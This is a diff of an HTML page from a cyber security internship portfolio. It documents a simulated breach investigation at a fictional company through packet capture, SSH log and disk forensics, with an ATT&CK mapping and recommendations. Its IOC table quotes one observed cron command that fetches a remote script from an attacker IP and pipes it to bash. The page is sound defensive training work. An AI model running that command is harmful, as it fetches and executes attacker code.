@@ -9,10 +9,9 @@
 :root{--bg:#f6f8fa;--card:#fff;--ink:#1b2733;--muted:#5b6770;--navy:#0b2545;--teal:#0e8a96;--line:#d5dee4;--soft:#eef4f6;--red:#c0392b}
 @media (prefers-color-scheme:dark){:root{--bg:#0e1620;--card:#162331;--ink:#e6edf3;--muted:#9fb0bf;--navy:#cfe3f5;--teal:#4fd1dd;--line:#2a3b4d;--soft:#1b2c3d;--red:#ff7b6b}}
 *{box-sizing:border-box}
-html{scroll-behavior:smooth}
+html{scroll-behavior:smooth;scroll-padding-top:64px}
 body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.6 -apple-system,"Segoe UI",Roboto,Arial,sans-serif;padding-top:env(safe-area-inset-top,0);padding-bottom:env(safe-area-inset-bottom,0)}
-header{background:var(--navy);color:#fff;padding:56px 20px 48px}
-@media (prefers-color-scheme:dark){header{background:#0b2545;color:#fff}}
+header{background:#0b2545;color:#fff;padding:56px 20px 48px}
 .wrap{max-width:960px;margin:0 auto;padding:0 20px}
 header .wrap{padding:0}
 .tag{letter-spacing:.14em;font-size:.8rem;color:#7fd6de;font-weight:700}
@@ -24,6 +23,7 @@ nav a{color:var(--muted);text-decoration:none;font-size:.92rem}
 nav a:hover{color:var(--teal)}
 section{padding:36px 0 8px}
 h2{color:var(--navy);font-size:1.5rem;border-bottom:3px solid var(--teal);display:inline-block;padding-bottom:4px;margin:0 0 18px}
+h3{color:var(--teal);margin:22px 0 8px;font-size:1.1rem}
 .grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:14px}
 .card{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:16px 18px}
 .card b{display:block;color:var(--teal);font-size:.8rem;letter-spacing:.08em;text-transform:uppercase;margin-bottom:4px}
@@ -41,9 +41,16 @@ code{background:var(--soft);padding:1px 6px;border-radius:5px;font-size:.9em;wor
 figure{margin:0;background:var(--card);border:1px solid var(--line);border-radius:10px;overflow:hidden}
 figure img{width:100%;display:block;cursor:zoom-in}
 figcaption{padding:10px 14px;color:var(--muted);font-size:.88rem}
+figcaption a{color:var(--teal);margin-left:6px;white-space:nowrap}
 .note{background:var(--soft);border-left:4px solid var(--teal);padding:12px 16px;border-radius:6px;color:var(--muted)}
 .btn{display:inline-block;background:var(--teal);color:#06222a;font-weight:700;text-decoration:none;padding:10px 18px;border-radius:8px}
+ul.tight,ol.tight{padding-left:20px}
+ul.tight li,ol.tight li{margin-bottom:6px}
 footer{padding:36px 20px;color:var(--muted);font-size:.9rem;text-align:center}
+.lb{position:fixed;inset:0;background:rgba(5,10,16,.92);display:none;align-items:center;justify-content:center;z-index:50;padding:20px;cursor:zoom-out}
+.lb.open{display:flex}
+.lb img{max-width:96vw;max-height:92vh;border-radius:6px;background:#fff}
+.lb button{position:absolute;top:calc(14px + env(safe-area-inset-top,0px));right:18px;background:#fff;color:#000;border:0;border-radius:8px;font-size:1rem;padding:8px 14px;cursor:pointer}
 </style>
 </head>
 <body>
@@ -52,10 +59,14 @@ footer{padding:36px 20px;color:var(--muted);font-size:.9rem;text-align:center}
 <h1>Operation DarkLeaf</h1>
 <p>An end-to-end investigation of a simulated breach at BrightLeaf Organics, built from a packet capture, an SSH log and a disk image.</p>
 </div></header>
-<nav><div class="wrap"><a href="#overview">Overview</a><a href="#facts">Key facts</a><a href="#timeline">Log timeline</a><a href="#evidence">Evidence</a><a href="#report">Full report</a></div></nav>
+<nav><div class="wrap">
+<a href="#overview">Overview</a><a href="#summary">Executive Summary</a><a href="#timeline">Timeline</a><a href="#phases">Phases 1–4</a><a href="#evidence">Evidence Gallery</a><a href="#mitre">MITRE ATT&amp;CK</a><a href="#findings">Findings &amp; IOCs</a><a href="#recommendations">Recommendations</a><a href="#report">Final Report</a><a href="#tools">Tools &amp; Disclaimer</a>
+</div></nav>
 
 <main class="wrap">
-<section id="overview"><h2>Overview</h2>
+
+<section id="overview"><h2>Home / Project Overview</h2>
+<p>BrightLeaf Organics was breached. Three pieces of evidence were handed to me as the incoming analyst: a packet capture, an SSH authentication log and a disk image. This project shows how I investigated each one and put the findings together into one story.</p>
 <div class="grid">
 <div class="card"><b>Phase 1</b>Network forensics with Wireshark</div>
 <div class="card"><b>Phase 2</b>SSH log analysis</div>
@@ -63,21 +74,16 @@ footer{padding:36px 20px;color:var(--muted);font-size:.9rem;text-align:center}
 <div class="card"><b>Phase 4</b>Connecting the evidence</div>
 <div class="card"><b>Final Report</b>Report and defence</div>
 </div>
-<p class="note" style="margin-top:16px">All work was done on the provided training evidence and my own lab VM. Sensitive values (password, flag) are redacted on this page.</p>
 </section>
 
-<section id="facts"><h2>Key facts from the evidence</h2>
-<div class="scroll"><table>
-<tr><th>Source</th><th>What the evidence shows</th></tr>
-<tr><td>Packet capture</td><td><code>10.10.0.50</code> scanned 12 TCP ports on <code>10.10.0.20</code>. Ports 21, 22 and 445 replied as open.</td></tr>
-<tr><td>Packet capture</td><td>An FTP login for <code>backup_svc</code> crossed the network in plain text (password redacted).</td></tr>
-<tr><td>Packet capture</td><td><code>10.10.0.12</code> sent 15 requests to <code>45.77.201.9</code> at about 20-second intervals. A Base64 header value decodes to <code>update.darkleaf-c2.net</code>.</td></tr>
-<tr><td>SSH log</td><td>10 failed logins from <code>45.77.201.9</code>, then a successful login for <code>backup_svc</code>.</td></tr>
-<tr><td>SSH log</td><td>The account ran <code>sudo</code> for <code>/bin/bash</code> and <code>crontab -e</code>, and a root cron job fetched <code>gate.php</code>.</td></tr>
-<tr><td>Disk image</td><td>The SHA-256 matched the issued hash. A deleted file listed the account, the destination IP and three staged files.</td></tr>
-</table></div></section>
+<section id="summary"><h2>Executive Summary</h2>
+<p>The investigation found signs of a cyberattack on BrightLeaf Organics. The signs include network scanning, FTP login details sent without encryption, repeated HTTP requests to an outside address, many failed SSH logins, one successful SSH login, root-level commands and a recovered deleted file.</p>
+<p>The authentication log shows that the account <code>backup_svc</code> logged in successfully from <code>45.77.201.9</code>. After that, the account used sudo to run a root shell and open the root crontab. A cron command then contacted the same outside IP address.</p>
+<p>Autopsy showed a deleted file named <code>_TAGING.TXT</code>. It lists <code>backup_svc</code> as the compromised account and names three staged files: <code>customers.csv</code>, <code>payroll_2026.xlsx</code> and <code>vpn_keys.zip</code>. The evidence does not prove that these files were actually sent outside the organisation.</p>
+</section>
 
-<section id="timeline"><h2>Log timeline (1 December)</h2>
+<section id="timeline"><h2>Investigation Timeline</h2>
+<p>Events from the SSH log, 1 December:</p>
 <ul class="timeline">
 <li><time>02:41:01–02:41:19</time><br>Ten failed SSH password attempts from 45.77.201.9, each for a different account name.</li>
 <li class="hot"><time>02:41:22</time><br>Successful SSH login for backup_svc from the same IP.</li>
@@ -85,29 +91,142 @@ footer{padding:36px 20px;color:var(--muted);font-size:.9rem;text-align:center}
 <li class="hot"><time>02:41:51</time><br>sudo used to open the root crontab.</li>
 <li class="hot"><time>02:42:06</time><br>Root cron job ran a command that fetched gate.php from 45.77.201.9.</li>
 </ul>
-<p class="note">The full timeline that combines the packet capture and disk evidence, with the kill chain and ATT&amp;CK mapping, is in the report.</p>
+<p class="note">The packet capture and the disk image show earlier and later activity. The combined timeline is in the final report.</p>
 </section>
 
-<section id="evidence"><h2>Evidence screenshots</h2>
+<section id="phases"><h2>Investigation Phases 1–4</h2>
+<h3>Phase 1 – Network forensics</h3>
+<ul class="tight">
+<li><code>10.10.0.50</code> scanned 12 TCP ports on <code>10.10.0.20</code>. Ports 21, 22 and 445 replied as open.</li>
+<li>An FTP login for <code>backup_svc</code> crossed the network in plain text. The password is redacted here.</li>
+<li><code>10.10.0.12</code> sent 15 repeated requests to <code>45.77.201.9</code>, about 20 seconds apart. A Base64 value in the <code>X-Update</code> header decodes to <code>update.darkleaf-c2.net</code>.</li>
+</ul>
+<h3>Phase 2 – Log analysis</h3>
+<ul class="tight">
+<li>10 failed SSH logins from <code>45.77.201.9</code>, followed by a successful login for <code>backup_svc</code>.</li>
+<li>The account ran sudo for <code>/bin/bash</code> and <code>crontab -e</code>. A root cron job then fetched <code>gate.php</code> from the same IP.</li>
+</ul>
+<h3>Phase 3 – Disk forensics</h3>
+<ul class="tight">
+<li>The SHA-256 of the disk image matched the issued hash.</li>
+<li>Autopsy showed two normal files and one deleted file, <code>_TAGING.TXT</code>, which I recovered.</li>
+<li>The recovered file lists the compromised account, the destination IP and three staged files.</li>
+</ul>
+<h3>Phase 4 – Connecting the evidence</h3>
+<ul class="tight">
+<li>The account <code>backup_svc</code> and the IP <code>45.77.201.9</code> appear in the network capture, the log and the disk image.</li>
+<li>The <code>gate.php</code> name appears in the HTTP requests, the root cron command and the recovered file.</li>
+</ul>
+</section>
+
+<section id="evidence"><h2>Evidence Gallery</h2>
+<p class="note" style="margin-bottom:16px">Click any image to enlarge it. Press Esc or click again to close. Sensitive values (password, flag, file paths) are redacted.</p>
 <div class="shots">
-<figure><img src="screenshots/fig01_image_hash.png" alt="SHA-256 of the disk image" loading="lazy"><figcaption>Fig. 1 – Disk image hash check</figcaption></figure>
-<figure><img src="screenshots/fig02_syn_scan.png" alt="SYN scan in Wireshark" loading="lazy"><figcaption>Fig. 2 – SYN scan from 10.10.0.50</figcaption></figure>
-<figure><img src="screenshots/fig03_open_ports.png" alt="SYN-ACK replies" loading="lazy"><figcaption>Fig. 3 – Open ports: 21, 22, 445</figcaption></figure>
-<figure><img src="screenshots/fig04_ftp_plaintext_login.png" alt="FTP login in plain text, password redacted" loading="lazy"><figcaption>Fig. 4 – FTP login in plain text (password redacted)</figcaption></figure>
-<figure><img src="screenshots/fig05_beacon_requests.png" alt="Repeated gate.php requests" loading="lazy"><figcaption>Fig. 5 – Repeated GET /gate.php requests</figcaption></figure>
-<figure><img src="screenshots/fig06_base64_decode.png" alt="Base64 decode in CyberChef" loading="lazy"><figcaption>Fig. 6 – Base64 header decoded</figcaption></figure>
-<figure><img src="screenshots/fig07_failed_ssh_logins.png" alt="Failed SSH logins" loading="lazy"><figcaption>Fig. 7 – Failed SSH logins</figcaption></figure>
-<figure><img src="screenshots/fig08_successful_login.png" alt="Successful SSH login" loading="lazy"><figcaption>Fig. 8 – Successful login</figcaption></figure>
-<figure><img src="screenshots/fig09_sudo_and_cron.png" alt="sudo and cron entries" loading="lazy"><figcaption>Fig. 9 – sudo and cron entries</figcaption></figure>
-<figure><img src="screenshots/fig10_autopsy_file_list.png" alt="Autopsy file list" loading="lazy"><figcaption>Fig. 10 – Autopsy file list</figcaption></figure>
-<figure><img src="screenshots/fig11_recovered_file.png" alt="Recovered deleted file, flag redacted" loading="lazy"><figcaption>Fig. 11 – Recovered file (flag redacted)</figcaption></figure>
+<figure><img src="screenshots/fig01_image_hash.png" alt="SHA-256 of the disk image" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig01_image_hash.png"><figcaption>Fig. 1 – Disk image hash check <a href="screenshots/fig01_image_hash.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig02_syn_scan.png" alt="SYN scan in Wireshark" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig02_syn_scan.png"><figcaption>Fig. 2 – SYN scan from 10.10.0.50 <a href="screenshots/fig02_syn_scan.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig03_open_ports.png" alt="SYN-ACK replies" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig03_open_ports.png"><figcaption>Fig. 3 – Open ports: 21, 22, 445 <a href="screenshots/fig03_open_ports.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig04_ftp_plaintext_login.png" alt="FTP login in plain text, password redacted" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig04_ftp_plaintext_login.png"><figcaption>Fig. 4 – FTP login in plain text (password redacted) <a href="screenshots/fig04_ftp_plaintext_login.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig05_beacon_requests.png" alt="Repeated gate.php requests" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig05_beacon_requests.png"><figcaption>Fig. 5 – Repeated GET /gate.php requests <a href="screenshots/fig05_beacon_requests.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig06_base64_decode.png" alt="Base64 decode in CyberChef" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig06_base64_decode.png"><figcaption>Fig. 6 – Base64 header decoded <a href="screenshots/fig06_base64_decode.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig07_failed_ssh_logins.png" alt="Failed SSH logins" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig07_failed_ssh_logins.png"><figcaption>Fig. 7 – Failed SSH logins <a href="screenshots/fig07_failed_ssh_logins.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig08_successful_login.png" alt="Successful SSH login" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig08_successful_login.png"><figcaption>Fig. 8 – Successful login <a href="screenshots/fig08_successful_login.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig09_sudo_and_cron.png" alt="sudo and cron entries" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig09_sudo_and_cron.png"><figcaption>Fig. 9 – sudo and cron entries <a href="screenshots/fig09_sudo_and_cron.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig10_autopsy_file_list.png" alt="Autopsy file list" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig10_autopsy_file_list.png"><figcaption>Fig. 10 – Autopsy file list <a href="screenshots/fig10_autopsy_file_list.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
+<figure><img src="screenshots/fig11_recovered_file.png" alt="Recovered deleted file, flag redacted" loading="lazy" tabindex="0" role="button" title="Click to enlarge" data-full="screenshots/fig11_recovered_file.png"><figcaption>Fig. 11 – Recovered file (flag redacted) <a href="screenshots/fig11_recovered_file.png" target="_blank" rel="noopener">Open full size</a></figcaption></figure>
 </div></section>
 
-<section id="report"><h2>Full report</h2>
-<p>The complete report has the executive summary, correlation, ATT&amp;CK mapping, risk register and recommendations.</p>
+<section id="mitre"><h2>MITRE ATT&amp;CK Mapping</h2>
+<p>MITRE ATT&amp;CK is a public framework that gives names and IDs to common attacker actions. The table below matches the activity found in this investigation to ATT&amp;CK techniques.</p>
+<div class="scroll"><table>
+<tr><th>Observed activity</th><th>Technique</th><th>ID</th></tr>
+<tr><td>Port scanning</td><td>Network Service Discovery</td><td>T1046</td></tr>
+<tr><td>Failed password attempts against several accounts</td><td>Brute Force: Password Guessing</td><td>T1110.001</td></tr>
+<tr><td>Successful login using backup_svc</td><td>Valid Accounts</td><td>T1078</td></tr>
+<tr><td>Root shell command execution</td><td>Unix Shell</td><td>T1059.004</td></tr>
+<tr><td>Root crontab activity</td><td>Scheduled Task/Job: Cron</td><td>T1053.003</td></tr>
+<tr><td>Repeated HTTP communication</td><td>Application Layer Protocol: Web Protocols</td><td>T1071.001</td></tr>
+<tr><td>Files prepared for possible theft</td><td>Data Staged</td><td>T1074</td></tr>
+</table></div>
+<p class="note" style="margin-top:16px">These are the techniques that best match the evidence. For example, the staging list shows files were prepared, but it does not prove they left the organisation.</p>
+</section>
+
+<section id="findings"><h2>Key Findings and IOCs</h2>
+<h3>Key findings</h3>
+<ul class="tight">
+<li>FTP was used without encryption, so a login was readable on the network.</li>
+<li>One outside IP tried ten different accounts over SSH, and one of them worked.</li>
+<li>After the login, root access and a scheduled job were set up.</li>
+<li>A deleted file still held the attacker’s staging list. Deleted does not mean gone.</li>
+</ul>
+<h3>Indicators of compromise (IOCs)</h3>
+<div class="scroll"><table>
+<tr><th>Type</th><th>Value</th><th>Where it was seen</th></tr>
+<tr><td>IP address</td><td><code>45.77.201.9</code></td><td>Capture, log, disk</td></tr>
+<tr><td>Domain</td><td><code>update.darkleaf-c2.net</code></td><td>Capture (Base64 header)</td></tr>
+<tr><td>Scanning IP</td><td><code>10.10.0.50</code></td><td>Capture</td></tr>
+<tr><td>Beaconing host</td><td><code>10.10.0.12</code></td><td>Capture</td></tr>
+<tr><td>Account</td><td><code>backup_svc</code></td><td>Capture, log, disk</td></tr>
+<tr><td>URL path</td><td><code>/gate.php?id=BL12</code></td><td>Capture</td></tr>
+<tr><td>Cron command</td><td><code>curl -s http://45.77.201.9/gate.php | bash</code></td><td>Log</td></tr>
+<tr><td>Staged files</td><td><code>customers.csv</code>, <code>payroll_2026.xlsx</code>, <code>vpn_keys.zip</code></td><td>Disk</td></tr>
+<tr><td>Deleted file</td><td><code>_TAGING.TXT</code></td><td>Disk</td></tr>
+<tr><td>Disk image SHA-256</td><td><code>048d855597d5345e58498caa71e8959862c694f38b7392ead7aac342998162de</code></td><td>Verified</td></tr>
+</table></div>
+</section>
+
+<section id="recommendations"><h2>Security Recommendations</h2>
+<ol class="tight">
+<li>Contain the affected systems and keep the evidence safe.</li>
+<li>Secure the <code>backup_svc</code> account: restrict it and change its password.</li>
+<li>Review remote access: SSH settings, approved source addresses and MFA.</li>
+<li>Investigate the outside IP address and domain before wider blocking.</li>
+<li>Review root cron jobs and sudo permissions. Keep copies of evidence before removing anything.</li>
+<li>Check whether the three staged files were opened, copied or sent out.</li>
+<li>Look for the same IP, domain, account or command on other systems.</li>
+<li>Keep monitoring and record every response action.</li>
+</ol>
+</section>
+
+<section id="report"><h2>Final Investigation Report</h2>
+<p>The complete report has the executive summary, evidence correlation, MITRE ATT&amp;CK mapping, risk register and recommendations.</p>
 <p><a class="btn" href="report/Operation_DarkLeaf_Report.pdf">Download the PDF report</a></p>
 </section>
+
+<section id="tools"><h2>Tools, Methodology and Disclaimer</h2>
+<div class="scroll"><table>
+<tr><th>Evidence</th><th>Tools used</th></tr>
+<tr><td>Packet capture</td><td>Wireshark, strings, CyberChef</td></tr>
+<tr><td>SSH log</td><td>Linux command line (grep)</td></tr>
+<tr><td>Disk image</td><td>PowerShell (SHA-256), Autopsy</td></tr>
+</table></div>
+<h3>Method</h3>
+<ol class="tight">
+<li>Verify the disk image hash before starting.</li>
+<li>Examine each evidence file on its own.</li>
+<li>Compare the three results to find what matches.</li>
+<li>Put the matching events into one timeline and map them to a known framework.</li>
+<li>Report the findings and recommend fixes.</li>
+</ol>
+<h3>Disclaimer</h3>
+<p class="note">This is a training investigation. All work was done on the provided practice evidence and my own lab machine. No real system was tested. The evidence files are not published here, and sensitive values such as the password and the flag are redacted.</p>
+</section>
+
 </main>
-<footer>Arjun Parihar · Tekloomy Cyber Security Internship</footer>
+<footer>[Your name] · Tekloomy Cyber Security Internship</footer>
+
+<div class="lb" id="lb" role="dialog" aria-modal="true" aria-label="Enlarged image"><button type="button" id="lbx">Close ✕</button><img id="lbi" alt=""></div>
+<script>
+(function(){
+var lb=document.getElementById('lb'),li=document.getElementById('lbi');
+function open(img){li.src=img.getAttribute('data-full')||img.src;li.alt=img.alt;lb.classList.add('open');document.body.style.overflow='hidden';}
+function close(){lb.classList.remove('open');li.removeAttribute('src');document.body.style.overflow='';}
+document.querySelectorAll('.shots img').forEach(function(im){
+im.addEventListener('click',function(){open(im);});
+im.addEventListener('keydown',function(e){if(e.key==='Enter'||e.key===' '){e.preventDefault();open(im);}});
+});
+lb.addEventListener('click',close);
+document.addEventListener('keydown',function(e){if(e.key==='Escape')close();});
+})();
+</script>
 </body>
 </html>
